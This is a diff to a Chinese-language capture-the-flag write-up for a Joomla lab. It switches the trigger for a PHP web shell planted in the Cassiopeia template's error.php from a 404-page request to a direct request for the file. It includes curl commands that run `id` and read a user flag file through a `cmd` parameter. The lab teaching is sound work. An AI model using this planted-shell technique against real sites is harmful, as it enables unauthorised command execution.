@@ -254,23 +254,25 @@ if (isset($_GET['cmd'])) {
 defined('_JEXEC') or die;
 ~~~
 
-这里仍然保留原有的 `defined('_JEXEC') or die;` 检查。模板文件由 Joomla 在处理 404 错误时加载，正常情况下 `_JEXEC` 已经定义；验证代码只在请求包含 `cmd` 参数时执行，随后立即结束响应，不影响普通页面。
+原始模板在文件开头执行 `defined('_JEXEC') or die;`。本题的验证代码被插入到这一检查之前，因此直接请求该文件也会执行；这正是当前 Lab 的独立 E2E 使用的触发方式。验证代码只在请求包含 `cmd` 参数时执行，随后立即结束响应。
 
-保存后，请求一个不存在的页面，让 Joomla 正常进入 404 错误处理流程。Joomla 会加载 Cassiopeia 的 `error.php` 模板，验证代码随之执行：
+保存后，直接请求该模板文件并验证执行身份：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/this-page-does-not-exist?cmd=id%20-un'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
 www-data
 ~~~
 
-返回结果为 `www-data`，说明 PHP 代码确实由 Web 服务执行，且当前执行账户是 `www-data`。这里使用的是 Joomla 正常的错误页面渲染路径，而不是直接请求模板文件。
+返回结果为 `www-data`，说明 PHP 代码确实由 Web 服务执行，且当前执行账户是 `www-data`。
+
+这里需要区分当前 Lab 与部分原题 Writeup 的触发方式：一些公开 Writeup 会请求不存在的页面，让 Joomla 在 404 处理中加载 `error.php`；当前 Lab 的 E2E 则直接请求 `error.php`。这是因为本题将验证代码放在 `_JEXEC` 检查之前，直接请求也会执行。两种方式调用的都是同一个模板文件，但本题应以当前镜像实际验证的直接请求路径为准。
 
 ## 7. 读取 Web Flag
 
 确认执行身份后，通过同一个 PHP 文件读取 Web 服务账户目录中的 Flag：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/this-page-does-not-exist?cmd=cat%20/home/www-data/user.txt'
+$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
 TTP{...}
 ~~~
 
